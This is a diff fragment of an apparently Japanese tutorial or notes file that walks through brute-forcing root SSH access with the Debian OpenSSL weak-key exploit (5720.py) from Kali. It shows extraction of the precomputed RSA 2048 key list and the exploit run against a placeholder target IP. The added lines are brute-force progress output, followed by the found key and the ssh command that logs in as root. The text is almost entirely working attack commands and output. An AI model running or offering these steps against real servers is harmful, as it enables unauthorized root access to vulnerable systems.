@@ -21,6 +21,25 @@ root@kali:~/Downloads# tar jfx debian_ssh_rsa_2048_x86.tar.bz2
 // 鍵リストを使用し総当り
 root@kali:~/Downloads# python 5720.py rsa/2048/ [対象サーバIP] root
 
+// 総当り実行中
+-OpenSSL Debian exploit- by ||WarCat team|| warcat.no-ip.org
+Tested 190 keys | Remaining 32578 keys | Aprox. Speed 38/sec
+Tested 385 keys | Remaining 32383 keys | Aprox. Speed 39/sec
+Tested 571 keys | Remaining 32197 keys | Aprox. Speed 37/sec
+Tested 765 keys | Remaining 32003 keys | Aprox. Speed 38/sec
+Tested 927 keys | Remaining 31841 keys | Aprox. Speed 32/sec
+.
+.
+.
+Tested 20270 keys | Remaining 12498 keys | Aprox. Speed 38/sec
+Tested 20459 keys | Remaining 12309 keys | Aprox. Speed 37/sec
+Tested 20654 keys | Remaining 12114 keys | Aprox. Speed 39/sec
+Tested 20846 keys | Remaining 11922 keys | Aprox. Speed 38/sec
+Tested 21036 keys | Remaining 11732 keys | Aprox. Speed 38/sec
+Tested 21229 keys | Remaining 11539 keys | Aprox. Speed 38/sec
+Tested 21422 keys | Remaining 11346 keys | Aprox. Speed 38/sec
+Tested 21614 keys | Remaining 11154 keys | Aprox. Speed 38/sec
+
 // 結果
 Key Found in file: [SSHキー]
 Execute: ssh -lroot -p22 -i rsa/2048//[SSHキー] [対象サーバIP]
